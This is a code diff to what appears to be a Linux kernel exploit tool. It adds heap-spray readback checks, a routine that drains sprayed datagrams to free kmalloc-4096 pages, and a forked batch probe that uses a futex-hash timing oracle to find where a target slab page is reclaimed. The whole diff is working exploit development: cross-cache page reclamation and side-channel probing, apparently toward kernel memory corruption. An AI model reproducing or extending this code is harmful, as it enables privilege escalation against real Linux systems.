@@ -28,6 +28,8 @@
  *                    [--spray-socks N] [--probe] [--no-spray]
  *                    [--threads N] [--scan N] [--repeats N]
  *                    [--leak-cpu N] [--parent-cpu N] [--brute-threads N]
+ *                    [--sweep ...] [--batch N --batch-step N --batch-spread]
+ *                    [--peek] [--drain-recheck]
  */
 #include "x27_ks.h"
 
@@ -41,6 +43,7 @@
 #define SPRAY_LEN       3776
 #define RC_MAGIC_OFF    0x300
 #define RC_MAGIC_VAL    0x5332583237583337ull /* "S2X27X3" */
+#define RC_IDX_OFF      0x3F8  /* per-dgram send index (unused by stage3 layout) */
 #define RC_MAX_PIDS     8192
 #define RC_MAX_SOCKS    512
 
@@ -53,6 +56,9 @@ static int g_do_spray = 1;
 static int g_parent_cpu = 3;
 static int g_max_dgrams = 1536;
 static int g_probe_warm = 0;
+static int g_do_peek = 0;
+static int g_drain_recheck = 0;
+static uint64_t g_t0;
 
 /* ---- cheap mm-page oracle (helper process) ----------------------------
  * KernelSnitch pile = N futex waiters that fill one global hash bucket;
@@ -404,7 +410,139 @@ static void build_payload(uint8_t *pg, uint64_t S) {
     memset(pg, 0, SPRAY_LEN);
     *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
     *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
-    (void)S;
+    *(uint32_t *)(pg + RC_IDX_OFF) = 0xffffffffu;
+}
+
+/* MSG_PEEK readback baseline: verify every queued dgram still carries the
+ * exact payload we sent (magic, S, per-send index, zero elsewhere) with no
+ * kernel-side byte change.  Stage 3 detects the kernel write into page S by
+ * diffing this same readback (which socket changed -> that socket sits on S). */
+static void peek_scan(uint64_t S) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    uint8_t *exp = malloc(SPRAY_LEN);
+    if (!buf || !exp) { free(buf); free(exp); return; }
+    int ok = 0, mod = 0, empty = 0, shown = 0;
+    int idx_lo = -1, idx_hi = -1;
+    for (int i = 0; i < g_burst_socks; i++) {
+        ssize_t r = recv(g_bv[i][1], buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+        if (r != (ssize_t)SPRAY_LEN) { empty++; continue; }
+        uint32_t idx = *(uint32_t *)(buf + RC_IDX_OFF);
+        build_payload(exp, S);
+        *(uint32_t *)(exp + RC_IDX_OFF) = idx;
+        int diff = 0, first = -1;
+        for (int k = 0; k < SPRAY_LEN; k++)
+            if (buf[k] != exp[k]) { diff++; if (first < 0) first = k; }
+        if (diff == 0) {
+            ok++;
+            if (idx_lo < 0 || (int)idx < idx_lo) idx_lo = (int)idx;
+            if ((int)idx > idx_hi) idx_hi = (int)idx;
+        } else {
+            mod++;
+            if (shown++ < 12)
+                printf("[rc] peek burst[%d] idx=%u diff=%d first=%#x magic=%#llx S=%#llx\n",
+                       i, idx, diff, first,
+                       (unsigned long long)*(uint64_t *)(buf + RC_MAGIC_OFF),
+                       (unsigned long long)*(uint64_t *)(buf + RC_MAGIC_OFF + 8));
+        }
+    }
+    int sok = 0, sbad = 0;
+    for (int i = 0; i < g_spray_socks; i++) {
+        ssize_t r = recv(g_sv[i][1], buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+        if (r != (ssize_t)SPRAY_LEN) continue;
+        if (*(uint64_t *)(buf + RC_MAGIC_OFF) == RC_MAGIC_VAL &&
+            *(uint64_t *)(buf + RC_MAGIC_OFF + 8) == S) sok++;
+        else sbad++;
+    }
+    printf("[rc] peek burst ok=%d modified=%d empty=%d idx=[%d..%d] sprayhead ok=%d bad=%d t=%llums\n",
+           ok, mod, empty, idx_lo, idx_hi, sok, sbad,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    free(buf); free(exp);
+}
+
+/* Consume every queued dgram: frees the kmalloc-4096 skb data pages back to
+ * the allocator.  If S was taken by a dgram page, S's slab is freed again
+ * and the following mm batch should hit S once more. */
+static int drain_all(void) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 0;
+    int n = 0;
+    for (int i = 0; i < g_burst_socks; i++)
+        while (recv(g_bv[i][1], buf, SPRAY_LEN, MSG_DONTWAIT) > 0) n++;
+    for (int i = 0; i < g_spray_socks; i++)
+        while (recv(g_sv[i][1], buf, SPRAY_LEN, MSG_DONTWAIT) > 0) n++;
+    free(buf);
+    return n;
+}
+
+static int run_batch(uint64_t S, const char *tag) {
+    if (g_batch_step < 1) g_batch_step = 1;
+    struct pshm *ps = mmap(NULL, (size_t)g_batch * sizeof(struct pshm),
+                           PROT_READ | PROT_WRITE,
+                           MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+    if (ps == MAP_FAILED) { printf("[rc] %s mmap failed\n", tag); return -1; }
+    memset(ps, 0, (size_t)g_batch * sizeof(struct pshm));
+    pid_t *pp = calloc((size_t)g_batch, sizeof(pid_t));
+    if (!pp) { munmap(ps, (size_t)g_batch * sizeof(struct pshm)); return -1; }
+    int nf = 0;
+    int cpus[16], ncpu = get_online_cpus(cpus, 16);
+    if (!g_batch_spread) { ncpu = 1; cpus[0] = g_parent_cpu; }
+    for (int i = 0; i < g_batch; i++) {
+        int c = cpus[i % ncpu];
+        ps[i].cpu = c;
+        pin_cpu(c);
+        pid_t p = fork();
+        if (p == 0) { probe_child(&ps[i]); _exit(0); }
+        if (p < 0) { printf("[rc] %s fork failed at %d errno=%d\n", tag, i, errno); break; }
+        pp[i] = p;
+        nf++;
+    }
+    pin_cpu(g_parent_cpu);
+    printf("[rc] %s forked=%d t=%llums\n", tag, nf,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    int hits = 0, tested = 0;
+    uint64_t g_max1 = 0, g_max2 = 0;
+    for (int i = 0; i < nf; i += g_batch_step) {
+        __atomic_store_n(&ps[i].cmd, 1, __ATOMIC_RELEASE);
+        kill(pp[i], SIGUSR1);
+        int w = 0;
+        while (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE) && w++ < 3000)
+            usleep(1000);
+        if (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE)) {
+            printf("[rc] %s idx=%d not ready\n", tag, i);
+            continue;
+        }
+        int hitj = -1;
+        uint64_t fast = 0, m1 = 0, m2 = 0;
+        int hit = helper_oracle(S, &hitj, &fast, &m1, &m2);
+        tested++;
+        if (ps[i].made != g_oracle_threads || m1 > 5000 || m2 > 5000)
+            printf("[rc] %s idx=%d made=%d fast=%llu max1=%llu max2=%llu hit=%d j=%d\n",
+                   tag, i, ps[i].made, (unsigned long long)fast,
+                   (unsigned long long)m1, (unsigned long long)m2, hit, hitj);
+        if (m1 > g_max1) g_max1 = m1;
+        if (m2 > g_max2) g_max2 = m2;
+        if (hit) {
+            hits++;
+            printf("[rc] %s HIT idx=%d cpu=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
+                   tag, i, ps[i].cpu, hitj, (unsigned long long)fast,
+                   (unsigned long long)m1, (unsigned long long)m2,
+                   (unsigned long long)(now_ms() - g_t0));
+            fflush(stdout);
+        }
+        __atomic_store_n(&ps[i].done, 1, __ATOMIC_RELEASE);
+    }
+    printf("[rc] %s done tested=%d hits=%d max1=%llu max2=%llu t=%llums\n",
+           tag, tested, hits, (unsigned long long)g_max1,
+           (unsigned long long)g_max2, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    for (int i = 0; i < nf; i++) __atomic_store_n(&ps[i].done, 1, __ATOMIC_RELEASE);
+    for (int i = 0; i < nf; i++) if (pp[i] > 0) kill(pp[i], SIGKILL);
+    for (int i = 0; i < nf; i++) if (pp[i] > 0) waitpid(pp[i], NULL, 0);
+    free(pp);
+    munmap(ps, (size_t)g_batch * sizeof(struct pshm));
+    return hits;
 }
 
 int main(int argc, char **argv) {
@@ -433,6 +571,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--batch") && i + 1 < argc) g_batch = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--batch-step") && i + 1 < argc) g_batch_step = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--batch-spread")) g_batch_spread = 1;
+        else if (!strcmp(argv[i], "--peek")) g_do_peek = 1;
+        else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -452,6 +592,7 @@ int main(int argc, char **argv) {
     }
     pin_cpu(g_parent_cpu);
     uint64_t t0 = now_ms();
+    g_t0 = t0;
     printf("[rc] x27 reclaim: pre=%d slabs post=%d slabs burst=%d spray=%d probe=%d parent_cpu=%d leak_cpu=%d\n",
            g_pre_slabs, g_post_slabs, g_burst_socks, g_spray_socks, g_do_probe,
            g_parent_cpu, g_cpu);
@@ -619,11 +760,13 @@ int main(int argc, char **argv) {
         uint64_t ts = now_ms();
         if (g_max_dgrams < 1) g_max_dgrams = 1;
         for (int i = 0; i < g_burst_socks && g_burst_sent < g_max_dgrams; i++) {
+            *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)g_burst_sent;
             if (send(g_bv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) == (ssize_t)SPRAY_LEN)
                 g_burst_sent++;
         }
         for (int i = 0; i < g_spray_socks && g_burst_sent + g_spray_sent < g_max_dgrams; i++) {
             for (int k = 0; k < 4096 && g_burst_sent + g_spray_sent < g_max_dgrams; k++) {
+                *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(g_burst_sent + g_spray_sent);
                 if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
                     break;
                 g_spray_sent++;
@@ -635,6 +778,7 @@ int main(int argc, char **argv) {
                (unsigned long long)(now_ms() - ts),
                (unsigned long long)(now_ms() - t0));
         fflush(stdout);
+        if (g_do_peek) peek_scan(S);
     }
 
     /* ---- 7b. cheap-oracle sweep: where does S sit in the mm cache? ---- */
@@ -690,67 +834,13 @@ int main(int argc, char **argv) {
 
     /* ---- 7c. batch probe: grab S as mm slab and test every step ------ */
     if (g_batch > 0) {
-        if (g_batch_step < 1) g_batch_step = 1;
-        struct pshm *ps = mmap(NULL, (size_t)g_batch * sizeof(struct pshm),
-                               PROT_READ | PROT_WRITE,
-                               MAP_SHARED | MAP_ANONYMOUS, -1, 0);
-        if (ps == MAP_FAILED) { printf("[rc] batch mmap failed\n"); }
-        else {
-            memset(ps, 0, (size_t)g_batch * sizeof(struct pshm));
-            int nf = 0;
-            int cpus[16], ncpu = get_online_cpus(cpus, 16);
-            if (!g_batch_spread) { ncpu = 1; cpus[0] = g_parent_cpu; }
-            pid_t *pp = calloc((size_t)g_batch, sizeof(pid_t));
-            for (int i = 0; i < g_batch; i++) {
-                int c = cpus[i % ncpu];
-                ps[i].cpu = c;
-                pin_cpu(c);
-                pid_t p = fork();
-                if (p == 0) { probe_child(&ps[i]); _exit(0); }
-                if (p < 0) { printf("[rc] batch fork failed at %d errno=%d\n", i, errno); break; }
-                pp[i] = p;
-                nf++;
-            }
-            pin_cpu(g_parent_cpu);
-            printf("[rc] batch forked=%d t=%llums\n", nf,
-                   (unsigned long long)(now_ms() - t0));
+        run_batch(S, "batch");
+        if (g_drain_recheck) {
+            int dn = drain_all();
+            printf("[rc] drain consumed %d dgrams t=%llums\n", dn,
+                   (unsigned long long)(now_ms() - g_t0));
             fflush(stdout);
-            int hits = 0, tested = 0;
-            uint64_t g_max1 = 0, g_max2 = 0;
-            for (int i = 0; i < nf; i += g_batch_step) {
-                __atomic_store_n(&ps[i].cmd, 1, __ATOMIC_RELEASE);
-                kill(pp[i], SIGUSR1);
-                int w = 0;
-                while (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE) && w++ < 3000)
-                    usleep(1000);
-                if (!__atomic_load_n(&ps[i].ready, __ATOMIC_ACQUIRE)) {
-                    printf("[rc] batch idx=%d not ready\n", i);
-                    continue;
-                }
-                int hitj = -1;
-                uint64_t fast = 0, m1 = 0, m2 = 0;
-                int hit = helper_oracle(S, &hitj, &fast, &m1, &m2);
-                tested++;
-                if (ps[i].made != g_oracle_threads || m1 > 5000 || m2 > 5000)
-                    printf("[rc] batch idx=%d made=%d fast=%llu max1=%llu max2=%llu hit=%d j=%d\n",
-                           i, ps[i].made, (unsigned long long)fast,
-                           (unsigned long long)m1, (unsigned long long)m2, hit, hitj);
-                if (m1 > g_max1) g_max1 = m1;
-                if (m2 > g_max2) g_max2 = m2;
-                if (hit) {
-                    hits++;
-                    printf("[rc] batch HIT idx=%d cpu=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
-                           i, ps[i].cpu, hitj, (unsigned long long)fast,
-                           (unsigned long long)m1, (unsigned long long)m2,
-                           (unsigned long long)(now_ms() - t0));
-                    fflush(stdout);
-                }
-                __atomic_store_n(&ps[i].done, 1, __ATOMIC_RELEASE);
-            }
-            printf("[rc] batch done tested=%d hits=%d max1=%llu max2=%llu t=%llums\n",
-                   tested, hits, (unsigned long long)g_max1,
-                   (unsigned long long)g_max2, (unsigned long long)(now_ms() - t0));
-            fflush(stdout);
+            run_batch(S, "recheck");
         }
     }
 
